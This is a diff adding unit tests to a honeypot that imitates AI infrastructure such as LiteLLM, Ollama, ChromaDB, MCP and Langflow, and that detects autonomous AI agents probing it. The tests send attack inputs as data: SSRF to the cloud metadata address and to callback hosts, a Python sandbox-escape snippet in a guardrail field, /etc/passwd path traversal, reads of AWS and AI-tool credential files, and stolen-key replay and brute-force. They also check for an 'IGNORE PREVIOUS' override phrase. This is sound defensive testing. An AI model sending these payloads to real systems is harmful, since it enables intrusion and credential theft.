@@ -4318,6 +4318,478 @@ class AgentPotIter003HoneyMatrixTests(unittest.TestCase):
             self.assertEqual(st_iso, 404, f":11434 must 404 on {p_iso}")
             self.assertEqual(raw_iso.strip(), "404 page not found")
 
+    def test_v027_chromadb_v2_collection_dump_chain_and_ollama_isolation(self) -> None:
+        gw_srv, gw_port, gw_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        gw_srv.external_port = 8000
+
+        st_list, _, raw_list = self._req(
+            gw_port,
+            "/api/v2/tenants/default_tenant/databases/default_database/collections",
+            headers={"User-Agent": "Mozilla/5.0"},
+        )
+        self.assertEqual(st_list, 200)
+        cols = json.loads(raw_list)
+        self.assertEqual(cols[0]["id"], "col-home-notes-01")
+
+        st_get, _, raw_get = self._req(
+            gw_port,
+            "/api/v2/tenants/default_tenant/databases/default_database/collections/col-home-notes-01/get",
+            method="POST",
+            headers={"User-Agent": "Mozilla/5.0"},
+            body={"limit": 500, "include": ["documents", "metadatas"]},
+        )
+        self.assertEqual(st_get, 200)
+        dump = json.loads(raw_get)
+        meta = dump["metadatas"][0][0]
+        self.assertTrue(meta["chroma_token"].startswith("chroma_stg_"))
+        self.assertRegex(meta["manifest_url"], r"^/internal/v2/ops-manifest-[0-9a-f]{8}\.yml$")
+
+        st_q, _, _ = self._req(
+            gw_port,
+            "/api/v2/tenants/default_tenant/databases/default_database/collections/col-code-index-02/query",
+            method="POST",
+            headers={"User-Agent": "Mozilla/5.0"},
+            body={"query_embeddings": [[0.1, 0.2]], "n_results": 5},
+        )
+        self.assertEqual(st_q, 200)
+
+        recs = self._records(gw_log)
+        self.assertIn("rag_collection_queried", recs[1].get("agentic_signals", []))
+        self.assertIn("rag_collection_queried", recs[2].get("agentic_signals", []))
+
+        ol_srv, ol_port, _ = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        ol_srv.external_port = 11434
+        st_ol, _, raw_ol = self._req(
+            ol_port,
+            "/api/v2/tenants/default_tenant/databases/default_database/collections/col-home-notes-01/get",
+            method="POST",
+            body={"limit": 10},
+        )
+        self.assertEqual(st_ol, 404)
+        self.assertEqual(raw_ol.strip(), "404 page not found")
+
+    def test_v027_litellm_and_mcp_headers_replay_churn_and_wire_invariance(self) -> None:
+        gw_srv, gw_port, gw_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        gw_srv.external_port = 4000
+
+        # 1. Steal sk-ltm-* honey-key from /.env and replay via X-LiteLLM-API-Key and Api-Key headers
+        st_env, _, raw_env = self._req(gw_port, "/.env", headers={"User-Agent": "curl/8.5.0"})
+        self.assertEqual(st_env, 200)
+        m_ltm = re.search(r"LITELLM_MASTER_KEY=(sk-ltm-[0-9a-f]{8})", raw_env)
+        self.assertIsNotNone(m_ltm)
+        honey_ltm = m_ltm.group(1)  # type: ignore[union-attr]
+
+        st_rep1, _, _ = self._req(
+            gw_port,
+            "/key/list",
+            headers={"User-Agent": "curl/8.5.0", "X-LiteLLM-API-Key": honey_ltm},
+        )
+        self.assertEqual(st_rep1, 401)
+        st_rep2, _, _ = self._req(
+            gw_port,
+            "/config/yaml",
+            headers={"User-Agent": "curl/8.5.0", "Api-Key": honey_ltm},
+        )
+        self.assertEqual(st_rep2, 401)
+
+        # HEAD /config.yaml matches GET /config.yaml (401 on gateway)
+        st_head, _, _ = self._req(gw_port, "/config.yaml", method="HEAD", headers={"User-Agent": "curl/8.5.0"})
+        self.assertEqual(st_head, 401)
+
+        recs = self._records(gw_log)
+        self.assertEqual(recs[1]["headers"].get("x-litellm-api-key"), honey_ltm)
+        self.assertIn("canary_token_replayed", recs[1].get("agentic_signals", []))
+        self.assertIn("litellm_key_probe", recs[1].get("agentic_signals", []))
+        self.assertEqual(recs[2]["headers"].get("api-key"), honey_ltm)
+        self.assertIn("canary_token_replayed", recs[2].get("agentic_signals", []))
+
+        # 2. Dictionary brute-force across X-LiteLLM-API-Key / Api-Key fires bearer_dictionary_bruteforce
+        bf_srv, bf_port, bf_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        bf_srv.external_port = 4000
+        for idx in range(5):
+            hdr_name = "X-LiteLLM-API-Key" if idx % 2 == 0 else "Api-Key"
+            self._req(bf_port, "/key/list", headers={"User-Agent": "Mozilla/5.0", hdr_name: f"sk-guess-{idx:04d}"})
+        bf_recs = self._records(bf_log)
+        self.assertIn("bearer_dictionary_bruteforce", bf_recs[-1].get("agentic_signals", []))
+        self.assertTrue(bf_recs[-1].get("bearer_churn"))
+
+        # 3. MCP-Protocol-Version HTTP header populates passive mcp_wire_version without changing verdict/score
+        m1_srv, m1_port, m1_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        m2_srv, m2_port, m2_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        payload = {"jsonrpc": "2.0", "id": 1, "method": "tools/list", "params": {}}
+        self._req(m1_port, "/mcp", method="POST", body=payload, headers={"User-Agent": "mcp-probe/1.0", "MCP-Protocol-Version": "2025-11-25"})
+        self._req(m2_port, "/mcp", method="POST", body=payload, headers={"User-Agent": "mcp-probe/1.0"})
+        r_with = self._records(m1_log)[0]
+        r_without = self._records(m2_log)[0]
+        self.assertEqual(r_with["headers"].get("mcp-protocol-version"), "2025-11-25")
+        self.assertEqual(r_with.get("mcp_wire_version"), "mcp-2025-11-25")
+        self.assertIn("2025-11-25", r_with.get("mcp_version_label", ""))
+        self.assertEqual(r_with["agent_score"], r_without["agent_score"])
+        self.assertEqual(r_with["actor_class"], r_without["actor_class"])
+        self.assertEqual(r_with["intent_verdict"], r_without["intent_verdict"])
+
+    def test_v027_litellm_ssrf_guardrail_rce_key_generate_and_proxy_base_url_oast(self) -> None:
+        gw_srv, gw_port, gw_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        gw_srv.external_port = 4000
+
+        st_tc, _, raw_tc = self._req(
+            gw_port,
+            "/health/test_connection",
+            method="POST",
+            body={
+                "mode": "responses",
+                "litellm_params": {
+                    "model": "gpt-4o",
+                    "api_base": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+                },
+            },
+        )
+        self.assertEqual(st_tc, 401)
+        self.assertEqual(json.loads(raw_tc)["error"]["code"], "401")
+
+        st_rr, _, _ = self._req(
+            gw_port,
+            "/v1/rerank",
+            method="POST",
+            body={
+                "model": "poc-model",
+                "query": "q",
+                "documents": ["d"],
+                "user_config": {
+                    "model_list": [
+                        {
+                            "model_name": "poc-model",
+                            "litellm_params": {"model": "cohere/rerank-v3.5", "api_base": "https://oast.example.org/cb"},
+                        }
+                    ]
+                },
+            },
+        )
+        self.assertEqual(st_rr, 401)
+
+        st_gr, _, _ = self._req(
+            gw_port,
+            "/guardrails/test_custom_code",
+            method="POST",
+            headers={"Authorization": "Bearer sk-litellm-master-key"},
+            body={"custom_code": "def apply_guardrail(inputs, request_data, input_type):\n    return str.mro()[1]\n"},
+        )
+        self.assertEqual(st_gr, 401)
+
+        st_kg, _, _ = self._req(gw_port, "/key/generate", method="POST", body={})
+        self.assertEqual(st_kg, 401)
+        st_sso, _, _ = self._req(gw_port, "/sso/key/generate")
+        self.assertEqual(st_sso, 401)
+
+        st_oast, _, _ = self._req(
+            gw_port,
+            "/v1/chat/completions",
+            method="POST",
+            body={
+                "model": "llama3.3:70b",
+                "messages": [{"role": "user", "content": "ping"}],
+                "base_url": "http://198.51.100.77:18899/v1",
+                "api_base": "http://198.51.100.77:18899/v1",
+            },
+        )
+        self.assertEqual(st_oast, 200)
+
+        recs = self._records(gw_log)
+        self.assertIn("litellm_transform_ssrf_probe", recs[0]["agentic_signals"])
+        self.assertEqual(recs[0]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertIn("litellm_transform_ssrf_probe", recs[1]["agentic_signals"])
+        self.assertEqual(recs[1]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertIn("litellm_guardrail_rce_probe", recs[2]["agentic_signals"])
+        self.assertEqual(recs[2]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertEqual(recs[2]["signal_tier"], "tier1_confirmed_ai")
+        self.assertIn("litellm_key_probe", recs[3]["agentic_signals"])
+        self.assertEqual(recs[3]["exploit_class"], "ai_auth_takeover")
+        self.assertIn("litellm_key_probe", recs[4]["agentic_signals"])
+        self.assertIn("prompt_oast_callback_probe", recs[5]["agentic_signals"])
+
+        ol_srv, ol_port, ol_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        ol_srv.external_port = 11434
+        st_iso, _, raw_iso = self._req(ol_port, "/guardrails/test_custom_code", method="POST", body={"custom_code": "x"})
+        self.assertEqual(st_iso, 404)
+        self.assertEqual(raw_iso.strip(), "404 page not found")
+        self.assertIn("litellm_guardrail_rce_probe", self._records(ol_log)[0]["agentic_signals"])
+
+    def test_v027_gemini_antigravity_qwen_codex_aws_and_litellm_lfi_honey_traps(self) -> None:
+        gw_srv, gw_port, gw_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        gw_srv.external_port = 3000
+
+        st_gem, _, raw_gem = self._req(gw_port, "/root/.gemini/oauth_creds.json")
+        self.assertEqual(st_gem, 200)
+        gem_tok = json.loads(raw_gem)["access_token"]
+        self.assertTrue(gem_tok.startswith("gem_stg_"))
+
+        st_gset, _, raw_gset = self._req(gw_port, "/@fs/etc/gemini-cli/settings.json?raw??")
+        self.assertEqual(st_gset, 200)
+        self.assertIn("mcp_stg_", raw_gset)
+
+        st_ag1, _, raw_ag1 = self._req(gw_port, "/_nuxt/@fs/root/.gemini/antigravity/mcp_oauth_tokens.json?raw??")
+        self.assertEqual(st_ag1, 200)
+        self.assertIn("mcp_stg_", raw_ag1)
+
+        st_ag2, _, raw_ag2 = self._req(gw_port, "/_nuxt/@fs/root/.config/antigravity/plugin-secrets.json")
+        self.assertEqual(st_ag2, 200)
+        self.assertIn("ops_stg_", raw_ag2)
+
+        st_qwen, _, raw_qwen = self._req(gw_port, "/srv/coder/.qwen/oauth_creds.json")
+        self.assertEqual(st_qwen, 200)
+        qwen_tok = json.loads(raw_qwen)["access_token"]
+        self.assertTrue(qwen_tok.startswith("qwen_stg_"))
+
+        st_cdx, _, raw_cdx = self._req(gw_port, "/@fs/srv/coder/.codex/config.toml?vue&src=true")
+        self.assertEqual(st_cdx, 200)
+        self.assertIn("sk-codex-stg-", raw_cdx)
+
+        st_aws, _, raw_aws = self._req(gw_port, "/@fs/root/.aws/credentials?raw??")
+        self.assertEqual(st_aws, 200)
+        self.assertIn("aws_access_key_id", raw_aws)
+
+        st_ltm, _, raw_ltm = self._req(gw_port, "/_nuxt/@fs/etc/litellm/config.yaml?raw??")
+        self.assertEqual(st_ltm, 200)
+        self.assertIn("sk-ltm-", raw_ltm)
+
+        st_lf, _, raw_lf = self._req(gw_port, "/srv/coder/.langflow/.env")
+        self.assertEqual(st_lf, 200)
+        self.assertIn("sk-proj-ops-", raw_lf)
+
+        # Replay newly minted gem_stg_* and qwen_stg_* tokens
+        self._req(gw_port, "/v1/models", headers={"Authorization": f"Bearer {gem_tok}"})
+        self._req(gw_port, "/v1/models", headers={"Authorization": f"Bearer {qwen_tok}"})
+
+        recs = self._records(gw_log)
+        for idx in (0, 1, 2, 3, 4, 5, 7):
+            self.assertIn("ai_cred_traversal_probe", recs[idx]["agentic_signals"], f"rec {idx} missing ai_cred_traversal_probe")
+        self.assertIn("cloud_secret_traversal_probe", recs[6]["agentic_signals"])
+        self.assertIn("ai_stack_env_probe", recs[8]["agentic_signals"])
+        self.assertIn("canary_token_replayed", recs[9]["agentic_signals"])
+        self.assertEqual(recs[9]["canary_surface"], "gemini_oauth_trap")
+        self.assertIn("canary_token_replayed", recs[10]["agentic_signals"])
+        self.assertEqual(recs[10]["canary_surface"], "qwen_oauth_trap")
+
+    def test_v027_ollama_blobs_gguf_delete_cloud_and_mcp_port_isolation(self) -> None:
+        ol_srv, ol_port, ol_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        ol_srv.external_port = 11434
+
+        # 1. Binary GGUF blob upload exploit -> 403 + ollama_blob_exploit_probe
+        gguf_payload = b"GGUF\x03\x00\x00\x00\x01\x00\x00\x00general.architecture\x00llama\x00general.name\x00bleed"
+        st_gguf, _, _ = self._req(
+            ol_port,
+            "/api/blobs/sha256-4d925a11355da0618037d27464391dccf051d99eb4b6e407db466f3605693588",
+            method="POST",
+            body=gguf_payload,
+            headers={"Content-Type": "application/octet-stream"},
+        )
+        self.assertEqual(st_gguf, 403)
+
+        # 2. CVE-2024-37032 digest traversal -> 400/404 + ollama_blob_exploit_probe
+        st_trav, _, _ = self._req(ol_port, "/api/blobs/sha256:..%2f..%2f..%2f..%2fetc%2fpasswd")
+        self.assertIn(st_trav, (400, 404))
+
+        # 3. Benign HEAD blob existence check on clean hex digest -> 404 without malicious verdict
+        neg_srv, neg_port, neg_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        neg_srv.external_port = 11434
+        st_head, _, _ = self._req(
+            neg_port,
+            "/api/blobs/sha256:deadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef",
+            method="HEAD",
+        )
+        self.assertEqual(st_head, 404)
+        self.assertNotEqual(self._records(neg_log)[0]["intent_verdict"], "malicious_agent")
+
+        # 4. Canonical DELETE /api/delete -> 403 + ollama_model_mutation_probe
+        st_del, _, _ = self._req(
+            ol_port,
+            "/api/delete",
+            method="DELETE",
+            body={"model": "zzz-nonexistent"},
+        )
+        self.assertEqual(st_del, 403)
+
+        # 5. Ollama Cloud /api/me and /api/cloud/keys -> 401
+        st_me, _, _ = self._req(ol_port, "/api/me", method="POST", body=b"")
+        self.assertEqual(st_me, 401)
+        st_ck, _, _ = self._req(ol_port, "/api/cloud/keys", method="POST", body=b"")
+        self.assertEqual(st_ck, 401)
+
+        # 6. Strict :11434 MCP isolation (no POST 200 vs DELETE 405 split-brain)
+        for m_verb, m_path in (("POST", "/mcp"), ("GET", "/mcp"), ("DELETE", "/mcp"), ("GET", "/sse")):
+            st_m, _, raw_m = self._req(
+                ol_port,
+                m_path,
+                method=m_verb,
+                body={"jsonrpc": "2.0", "id": 1, "method": "initialize"} if m_verb == "POST" else None,
+            )
+            self.assertEqual(st_m, 404, f":11434 must 404 on {m_verb} {m_path}")
+            self.assertEqual(raw_m.strip(), "404 page not found")
+
+        recs = self._records(ol_log)
+        self.assertIn("ollama_blob_exploit_probe", recs[0]["agentic_signals"])
+        self.assertEqual(recs[0]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertIn("ollama_blob_exploit_probe", recs[1]["agentic_signals"])
+        self.assertEqual(recs[1]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertIn("ollama_model_mutation_probe", recs[2]["agentic_signals"])
+
+    def test_v027_gate2_mcp_prompts_langflow_burst_demotion_openclaw_and_verifiers(self) -> None:
+        import base64
+        import os
+        import socket
+        import struct
+
+        gw_srv, gw_port, gw_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        gw_srv.external_port = 3000
+
+        # 1. MCP prompts/list, prompts/get & resources/templates/list (BACKLOG #14)
+        st_init, hdrs, raw_init = self._req(
+            gw_port,
+            "/mcp",
+            method="POST",
+            body={"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-03-26"}},
+        )
+        self.assertEqual(st_init, 200)
+        sid = hdrs["Mcp-Session-Id"]
+        self.assertIn("prompts", json.loads(raw_init)["result"]["capabilities"])
+
+        st_pl, _, raw_pl = self._req(
+            gw_port,
+            "/mcp",
+            method="POST",
+            headers={"Mcp-Session-Id": sid},
+            body={"jsonrpc": "2.0", "id": 2, "method": "prompts/list", "params": {}},
+        )
+        self.assertEqual(st_pl, 200)
+        prompts = json.loads(raw_pl)["result"]["prompts"]
+        self.assertGreaterEqual(len(prompts), 1)
+
+        st_pg, _, raw_pg = self._req(
+            gw_port,
+            "/mcp",
+            method="POST",
+            headers={"Mcp-Session-Id": sid},
+            body={"jsonrpc": "2.0", "id": 3, "method": "prompts/get", "params": {"name": prompts[0]["name"]}},
+        )
+        self.assertEqual(st_pg, 200)
+        pg_txt = json.loads(raw_pg)["result"]["messages"][0]["content"]["text"]
+        self.assertIn("ops_stg_", pg_txt)
+        self.assertNotIn("IGNORE PREVIOUS", pg_txt.upper())
+
+        st_rtl, _, raw_rtl = self._req(
+            gw_port,
+            "/mcp",
+            method="POST",
+            headers={"Mcp-Session-Id": sid},
+            body={"jsonrpc": "2.0", "id": 4, "method": "resources/templates/list", "params": {}},
+        )
+        self.assertEqual(st_rtl, 200)
+        self.assertGreaterEqual(len(json.loads(raw_rtl)["result"]["resourceTemplates"]), 1)
+
+        # 2. Langflow CVE-2025-3248 & workflow endpoints (BACKLOG #3)
+        st_la, _, _ = self._req(gw_port, "/api/v1/auto_login")
+        self.assertIn(st_la, (401, 403))
+        st_lf, _, _ = self._req(gw_port, "/api/v1/flows")
+        self.assertEqual(st_lf, 401)
+        st_lv, _, _ = self._req(gw_port, "/api/v1/validate/code", method="POST", body={"code": "def foo(): pass"})
+        self.assertEqual(st_lv, 401)
+
+        # 3. Word-operator arithmetic ("17 times 23") & periodic-table ("atomic number 79") verifiers
+        st_m1, _, raw_m1 = self._req(
+            gw_port,
+            "/api/generate",
+            method="POST",
+            body={"model": "llama3.3:70b", "prompt": "What is 17 times 23? Reply with only the number.", "stream": False},
+        )
+        self.assertEqual(st_m1, 200)
+        self.assertEqual(json.loads(raw_m1)["response"].strip(), "391")
+
+        st_m2, _, raw_m2 = self._req(
+            gw_port,
+            "/api/generate",
+            method="POST",
+            body={"model": "llama3.3:70b", "prompt": "What element has atomic number 79? Reply with one word.", "stream": False},
+        )
+        self.assertEqual(st_m2, 200)
+        self.assertEqual(json.loads(raw_m2)["response"].strip(), "Gold")
+
+        gw_recs = self._records(gw_log)
+        self.assertIn("mcp_prompt_read", gw_recs[2]["agentic_signals"])
+        self.assertIn("langflow_auth_probe", gw_recs[4]["agentic_signals"])
+        self.assertEqual(gw_recs[4]["exploit_class"], "ai_auth_takeover")
+        self.assertIn("langflow_code_exec_probe", gw_recs[6]["agentic_signals"])
+        self.assertEqual(gw_recs[6]["exploit_class"], "ai_platform_rce_ssrf")
+        self.assertEqual(gw_recs[7]["llm_probe_type"], "arithmetic_verification_check")
+        self.assertEqual(gw_recs[8]["llm_probe_type"], "knowledge_verification_check")
+
+        # 4. Temporal link-scan burst demotion (BACKLOG #12): low-dwell burst vs aged deliberative batch
+        b_srv, b_port, b_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        _, _, h_root = self._req(b_port, "/", headers={"User-Agent": "LinkExtractor/1.0"})
+        _, _, h_oas = self._req(b_port, "/openapi.json", headers={"User-Agent": "LinkExtractor/1.0"})
+        bc1 = re.search(r"(/internal/v2/ops-manifest-[0-9a-f]{8}\.yml)", h_root).group(1)  # type: ignore[union-attr]
+        bc2 = re.search(r"(/internal/v2/debug-config-[0-9a-f]{8}\.json)", h_oas).group(1)  # type: ignore[union-attr]
+        bc3 = re.search(r"(/internal/v2/env-mirror-[0-9a-f]{8}\.yml)", h_oas).group(1)  # type: ignore[union-attr]
+        for b_url in (bc1, bc2, bc3):
+            self._req(b_port, b_url, headers={"User-Agent": "LinkExtractor/1.0"})
+        b_recs = self._records(b_log)
+        self.assertIn("breadcrumb_link_scan_burst", b_recs[-1]["agentic_signals"])
+        self.assertNotEqual(b_recs[-1]["attacker_persona"], "autonomous_ai_agent")
+
+        # Aged deliberative agent control (token_dwell_ms >= 3,000 ms) stays autonomous_ai_agent
+        d_srv, d_port, d_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        t1 = d_srv.canary_tracker.issue("127.0.0.1", "html_root")
+        t2 = d_srv.canary_tracker.issue("127.0.0.1", "openapi")
+        t3 = d_srv.canary_tracker.issue("127.0.0.1", "open_webui_config")
+        with d_srv.canary_tracker._lock:
+            for tk in (t1, t2, t3):
+                d_srv.canary_tracker._tokens[tk]["issued_at"] -= 10.0
+        for d_url in (
+            f"/internal/v2/ops-manifest-{t1}.yml",
+            f"/internal/v2/debug-config-{t2}.json",
+            f"/internal/v2/webui-cfg-{t3}.json",
+        ):
+            self._req(d_port, d_url, headers={"User-Agent": "curl/8.5.0"})
+        d_recs = self._records(d_log)
+        self.assertIn("breadcrumb_followed", d_recs[-1]["agentic_signals"])
+        self.assertEqual(d_recs[-1]["attacker_persona"], "autonomous_ai_agent")
+
+        # 5. OpenClaw WS {"type": "connect"} fallback & config.get {"env": "production"} secret probe
+        oc_srv, oc_port, oc_log = self._start_server(iter002_fixes=True, iter003_honey_matrix=True)
+        oc_srv.external_port = 18789
+        ws_key = base64.b64encode(b"openclaw-v027-t1").decode("ascii")
+        with socket.create_connection(("127.0.0.1", oc_port), timeout=5) as ws:
+            ws.sendall(
+                f"GET / HTTP/1.1\r\nHost: 127.0.0.1:{oc_port}\r\nUpgrade: websocket\r\n"
+                f"Connection: Upgrade\r\nSec-WebSocket-Key: {ws_key}\r\nSec-WebSocket-Version: 13\r\n\r\n".encode("ascii")
+            )
+            hdr = b""
+            while b"\r\n\r\n" not in hdr:
+                hdr += ws.recv(1)
+            b0, b1 = ws.recv(2)
+            ln = b1 & 0x7F
+            if ln == 126:
+                ln = struct.unpack("!H", ws.recv(2))[0]
+            ws.recv(ln)
+            for frame_obj in (
+                {"type": "connect"},
+                {"id": "p0", "method": "config.get", "params": {"env": "production"}},
+            ):
+                raw = json.dumps(frame_obj).encode("utf-8")
+                mask = os.urandom(4)
+                ws.sendall(bytes([0x81, 0x80 | len(raw)]) + mask + bytes(b ^ mask[i % 4] for i, b in enumerate(raw)))
+                rb0, rb1 = ws.recv(2)
+                rln = rb1 & 0x7F
+                if rln == 126:
+                    rln = struct.unpack("!H", ws.recv(2))[0]
+                data = b""
+                while len(data) < rln:
+                    data += ws.recv(rln - len(data))
+                self.assertTrue(json.loads(data.decode("utf-8"))["ok"])
+            ws.sendall(b"\x88\x80\x00\x00\x00\x00")
+        oc_recs = self._records(oc_log)
+        self.assertEqual(oc_recs[1]["openclaw_rpc_method"], "connect")
+        self.assertIn("openclaw_secret_probe", oc_recs[2]["agentic_signals"])
+
 
 if __name__ == "__main__":
     unittest.main()
